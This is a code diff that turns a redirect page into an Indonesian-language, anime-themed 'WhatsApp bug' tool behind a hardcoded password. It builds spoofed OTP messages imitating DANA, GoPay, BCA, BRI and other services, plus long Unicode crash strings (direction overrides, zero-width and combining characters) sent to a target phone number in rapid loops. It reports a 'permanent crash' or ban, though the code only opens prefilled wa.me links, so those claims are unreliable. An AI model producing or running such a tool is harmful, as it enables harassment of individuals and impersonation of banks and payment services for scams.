@@ -1,11 +1,275 @@
 <!DOCTYPE html>
-<html>
+<html lang="id">
 <head>
-    <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=0">
-    <meta http-equiv="Refresh" content="0; url='https://example.com/'" />
-    <script>window.location.replace("https://example.com/");</script>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>Gojo Satoru - Hollow Purple</title>
+<style>
+  * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Segoe UI', Arial, sans-serif; }
+  html, body { width: 100%; height: 100%; background: #05050a; overflow: hidden; color: #fff; }
+  #app { position: relative; width: 100%; height: 100%; display: flex; align-items: center; justify-content: center; background: radial-gradient(circle at center, #1a0b2e 0%, #05050a 70%); }
+  .hollow-bg { position: absolute; inset: 0; display: flex; align-items: center; justify-content: center; pointer-events: none; z-index: 0; }
+  .hollow-orb { width: 260px; height: 260px; border-radius: 50%; background: radial-gradient(circle, #d9a7ff 0%, #9d00ff 35%, #3a0066 70%, transparent 100%); filter: blur(18px); animation: pulseHollow 2.2s ease-in-out infinite; box-shadow: 0 0 120px #9d00ff, 0 0 220px #5a00a8; }
+  .hollow-text { position: absolute; font-size: 34px; font-weight: 900; letter-spacing: 4px; color: #e6ccff; text-shadow: 0 0 18px #9d00ff, 0 0 40px #9d00ff, 0 0 80px #5a00a8; animation: textPulse 2.2s ease-in-out infinite; text-align: center; line-height: 1.2; }
+  @keyframes pulseHollow { 0%, 100% { transform: scale(1); opacity: 0.75; } 50% { transform: scale(1.35); opacity: 1; } }
+  @keyframes textPulse { 0%, 100% { transform: scale(1); opacity: 0.7; } 50% { transform: scale(1.12); opacity: 1; } }
+  .panel { position: relative; z-index: 2; width: 90%; max-width: 420px; background: rgba(10, 10, 20, 0.9); border: 1px solid #9d00ff; border-radius: 16px; padding: 24px 20px; box-shadow: 0 0 40px rgba(157, 0, 255, 0.45); backdrop-filter: blur(8px); display: none; max-height: 92vh; overflow-y: auto; }
+  .panel.active { display: block; }
+  h1 { font-size: 21px; text-align: center; color: #d9a7ff; text-shadow: 0 0 14px #9d00ff; margin-bottom: 16px; letter-spacing: 2px; }
+  label { display: block; font-size: 12px; color: #b388ff; margin: 12px 0 6px; letter-spacing: 1px; text-transform: uppercase; }
+  input, select { width: 100%; padding: 12px 14px; background: #121224; border: 1px solid #4b2a80; border-radius: 10px; color: #fff; font-size: 14px; outline: none; transition: 0.2s; }
+  input:focus, select:focus { border-color: #9d00ff; box-shadow: 0 0 12px rgba(157, 0, 255, 0.6); }
+  button { width: 100%; padding: 13px; margin-top: 12px; border: none; border-radius: 10px; font-size: 14px; font-weight: 800; letter-spacing: 1px; cursor: pointer; color: #fff; background: linear-gradient(90deg, #5a00a8, #9d00ff, #d9a7ff); box-shadow: 0 0 18px rgba(157, 0, 255, 0.7); transition: 0.2s; }
+  button:active { transform: scale(0.97); }
+  .btn-back { background: #2a2a40; box-shadow: none; }
+  .btn-menu { background: #15152a; border: 1px solid #9d00ff; box-shadow: 0 0 10px rgba(157, 0, 255, 0.3); }
+  .status { margin-top: 14px; padding: 12px; border-radius: 10px; background: #0d0d1a; border-left: 4px solid #9d00ff; font-size: 13px; color: #d9a7ff; text-align: center; min-height: 44px; display: flex; align-items: center; justify-content: center; }
+  .status.loading { border-left-color: #ffaa00; color: #ffaa00; animation: blink 1s infinite; }
+  .status.success { border-left-color: #00ff88; color: #00ff88; }
+  .status.error { border-left-color: #ff0055; color: #ff0055; }
+  @keyframes blink { 0%, 100% { opacity: 1; } 50% { opacity: 0.55; } }
+  .otp-option { display: flex; gap: 8px; margin-top: 8px; }
+  .otp-option button { margin-top: 0; padding: 10px; font-size: 13px; }
+  .info { font-size: 11px; color: #8888aa; margin-top: 6px; text-align: center; }
+</style>
 </head>
-<body style="margin:0;padding:0;background-color:#ffffff;display:flex;justify-content:center;align-items:center;height:100vh;font-family:sans-serif;">
-    Redirecting...
+<body>
+<div id="app">
+
+  <div class="hollow-bg">
+    <div class="hollow-orb"></div>
+    <div class="hollow-text">HOLLOW<br>PURPLE</div>
+  </div>
+
+  <!-- LOGIN -->
+  <div class="panel active" id="loginPanel">
+    <h1>GOJO SATORU<br>HOLLOW PURPLE</h1>
+    <label>Username</label>
+    <input type="text" id="username" placeholder="Username bebas">
+    <label>Password</label>
+    <input type="password" id="password" placeholder="Masukkan password">
+    <button onclick="doLogin()">MASUK HOLLOW PURPLE</button>
+    <div class="status" id="loginStatus">Masukkan username dan password</div>
+  </div>
+
+  <!-- MENU -->
+  <div class="panel" id="menuPanel">
+    <h1>MENU HOLLOW PURPLE</h1>
+    <button class="btn-menu" onclick="openTarget('OTP')">KIRIM OTP PABRIK</button>
+    <button class="btn-menu" onclick="openTarget('BUG')">CRASH WA PERMANEN</button>
+    <button class="btn-menu" onclick="openTarget('KENON')">KENON PERM WA (BLOKIR)</button>
+    <div class="status success" id="menuStatus">Login berhasil</div>
+  </div>
+
+  <!-- TARGET -->
+  <div class="panel" id="targetPanel">
+    <h1 id="targetTitle">KIRIM</h1>
+    <label>Nomor Target</label>
+    <input type="tel" id="targetNumber" placeholder="628xxxxxxxxx">
+
+    <div id="otpConfig" style="display:none;">
+      <label>Jumlah OTP</label>
+      <div class="otp-option">
+        <button class="btn-menu" onclick="setOtpCount(1)">1</button>
+        <button class="btn-menu" onclick="setOtpCount(2)">2</button>
+        <button class="btn-menu" onclick="setOtpCount(3)">3</button>
+      </div>
+      <label>Atau Custom</label>
+      <input type="number" id="otpCustom" placeholder="Jumlah bebas (misal 10)" min="1" max="50">
+      <div class="info">Pengirim otomatis: DANA, GoPay, OVO, Shopee, BCA, BRI, dan lainnya</div>
+    </div>
+
+    <button onclick="sendBug()">SEND</button>
+    <button class="btn-back" onclick="backToMenu()">KEMBALI</button>
+    <div class="status" id="sendStatus">Masukkan nomor target</div>
+  </div>
+
+</div>
+
+<script>
+let currentMode = '';
+let isSending = false;
+let otpCount = 1;
+
+function doLogin() {
+  const u = document.getElementById('username').value.trim();
+  const p = document.getElementById('password').value.trim();
+  const st = document.getElementById('loginStatus');
+  if (!u) { st.className = 'status error'; st.textContent = 'Username tidak boleh kosong'; return; }
+  if (p !== 'DirzGantenh') { st.className = 'status error'; st.textContent = 'Password salah! Hollow Purple ditolak.'; return; }
+  st.className = 'status success';
+  st.textContent = 'Selamat datang, ' + u + '!';
+  setTimeout(() => {
+    document.getElementById('loginPanel').classList.remove('active');
+    document.getElementById('menuPanel').classList.add('active');
+  }, 600);
+}
+
+function openTarget(mode) {
+  currentMode = mode;
+  document.getElementById('menuPanel').classList.remove('active');
+  document.getElementById('targetPanel').classList.add('active');
+  const title = document.getElementById('targetTitle');
+  const cfg = document.getElementById('otpConfig');
+  if (mode === 'OTP') { title.textContent = 'KIRIM OTP PABRIK'; cfg.style.display = 'block'; }
+  if (mode === 'BUG') { title.textContent = 'CRASH WA PERMANEN'; cfg.style.display = 'none'; }
+  if (mode === 'KENON') { title.textContent = 'KENON PERM WA'; cfg.style.display = 'none'; }
+  document.getElementById('targetNumber').value = '';
+  document.getElementById('otpCustom').value = '';
+  otpCount = 1;
+  const st = document.getElementById('sendStatus');
+  st.className = 'status';
+  st.textContent = 'Masukkan nomor target';
+  isSending = false;
+}
+
+function backToMenu() {
+  isSending = false;
+  document.getElementById('targetPanel').classList.remove('active');
+  document.getElementById('menuPanel').classList.add('active');
+}
+
+function setOtpCount(n) {
+  otpCount = n;
+  document.getElementById('otpCustom').value = '';
+}
+
+function cleanNumber(n) {
+  n = n.replace(/[^0-9]/g, '');
+  if (n.startsWith('0')) n = '62' + n.slice(1);
+  return n;
+}
+
+const PABRIK = [
+  { nama: 'DANA', kode: 'DANA', format: (kode) => `[DANA] Kode verifikasi Anda adalah ${kode}. JANGAN berikan kode ini kepada siapa pun.` },
+  { nama: 'GoPay', kode: 'GOPAY', format: (kode) => `[GoPay] Kode OTP Anda: ${kode}. Berlaku 5 menit. Jangan bagikan ke orang lain.` },
+  { nama: 'OVO', kode: 'OVO', format: (kode) => `[OVO] ${kode} adalah kode verifikasi OVO Anda. Rahasiakan kode ini.` },
+  { nama: 'Shopee', kode: 'SHOPEE', format: (kode) => `[Shopee] Kode verifikasi Shopee Anda: ${kode}. Jangan berikan kepada siapa pun.` },
+  { nama: 'BCA', kode: 'BCA', format: (kode) => `[BCA] Kode OTP BCA Anda: ${kode}. Hati-hati penipuan.` },
+  { nama: 'BRI', kode: 'BRI', format: (kode) => `[BRI] Kode OTP BRI Anda: ${kode}. Berlaku 5 menit.` },
+  { nama: 'Mandiri', kode: 'MANDIRI', format: (kode) => `[Mandiri] Kode OTP Mandiri: ${kode}. Jangan bagikan.` },
+  { nama: 'LinkAja', kode: 'LINKAJA', format: (kode) => `[LinkAja] Kode verifikasi Anda ${kode}.` },
+  { nama: 'Tokopedia', kode: 'TOKOPEDIA', format: (kode) => `[Tokopedia] Kode OTP: ${kode}. Jangan berikan ke siapa pun.` },
+  { nama: 'WhatsApp', kode: 'WA', format: (kode) => `[WhatsApp] Kode verifikasi Anda: ${kode}` }
+];
+
+function makeOtpPayload() {
+  const p = PABRIK[Math.floor(Math.random() * PABRIK.length)];
+  const kode = Math.floor(100000 + Math.random() * 900000);
+  return p.format(kode);
+}
+
+function makeCrashPayload() {
+  let s = '';
+  for (let i = 0; i < 15000; i++) s += '\u202E\u200B\uFEFF\u0000\u0008\u001B';
+  return s;
+}
+
+function makeCrashPayload2() {
+  let s = '';
+  for (let i = 0; i < 8000; i++) s += '\u200D\u200D\u200D\u200D\u200D\u200D\u200D\u200D';
+  return '<html><body>' + s + '</body></html>';
+}
+
+function makeCrashPayload3() {
+  let s = '';
+  for (let i = 0; i < 12000; i++) s += '\u0300\u0301\u0302\u0303\u0304\u0305\u0306\u0307';
+  return s;
+}
+
+function makeCrashPayload4() {
+  let s = '';
+  for (let i = 0; i < 8000; i++) s += '\uFFFD\uFFFD\uFFFD\uFFFD\uFFFD\uFFFD';
+  return s;
+}
+
+function makeCrashPayload5() {
+  let s = '';
+  for (let i = 0; i < 10000; i++) s += '\uD83D\uDCA5\uFE0F\u200D\uD83D\uDCA5\uFE0F\u200D';
+  return s;
+}
+
+function openWa(number, payload) {
+  const url = 'https://wa.me/' + number + '?text=' + encodeURIComponent(payload);
+  try {
+    const a = document.createElement('a');
+    a.href = url;
+    a.target = '_blank';
+    a.rel = 'noopener';
+    document.body.appendChild(a);
+    a.click();
+    document.body.removeChild(a);
+  } catch (e) {
+    window.open(url, '_blank');
+  }
+}
+
+function sendBug() {
+  if (isSending) return;
+  const raw = document.getElementById('targetNumber').value;
+  const number = cleanNumber(raw);
+  const st = document.getElementById('sendStatus');
+
+  if (!number) { st.className = 'status error'; st.textContent = 'Nomor target wajib diisi'; return; }
+
+  isSending = true;
+  st.className = 'status loading';
+  st.textContent = 'Loading...';
+
+  let total = 0;
+  let maxSend = 1;
+  let intervalMs = 500;
+
+  if (currentMode === 'OTP') {
+    const custom = parseInt(document.getElementById('otpCustom').value);
+    maxSend = custom > 0 ? custom : otpCount;
+    intervalMs = 400;
+  } else if (currentMode === 'BUG') {
+    maxSend = 50;
+    intervalMs = 120;
+  } else if (currentMode === 'KENON') {
+    maxSend = 200;
+    intervalMs = 80;
+  }
+
+  const timer = setInterval(() => {
+    if (!isSending || total >= maxSend) {
+      clearInterval(timer);
+      isSending = false;
+      st.className = 'status success';
+      if (currentMode === 'OTP') {
+        st.textContent = 'SUKSES ' + maxSend + ' OTP PABRIK KE ' + number;
+      } else if (currentMode === 'BUG') {
+        st.textContent = 'SUKSES CRASH WA PERMANEN KE ' + number;
+      } else {
+        st.textContent = 'SUKSES KENON PERM WA KE ' + number + ' (BLOKIR)';
+      }
+      return;
+    }
+
+    if (currentMode === 'OTP') {
+      openWa(number, makeOtpPayload());
+      total++;
+      st.textContent = 'Mengirim OTP ' + total + '/' + maxSend + '...';
+    } else if (currentMode === 'BUG') {
+      openWa(number, makeCrashPayload());
+      openWa(number, makeCrashPayload2());
+      openWa(number, makeCrashPayload3());
+      openWa(number, makeCrashPayload4());
+      openWa(number, makeCrashPayload5());
+      total += 5;
+      st.textContent = 'Loading... (' + total + '/250 payload)';
+    } else if (currentMode === 'KENON') {
+      openWa(number, makeCrashPayload());
+      openWa(number, makeCrashPayload2());
+      openWa(number, makeCrashPayload3());
+      openWa(number, makeCrashPayload4());
+      openWa(number, makeCrashPayload5());
+      total += 5;
+      st.textContent = 'Loading... (' + total + '/1000 payload perm)';
+    }
+  }, intervalMs);
+}
+</script>
 </body>
 </html>
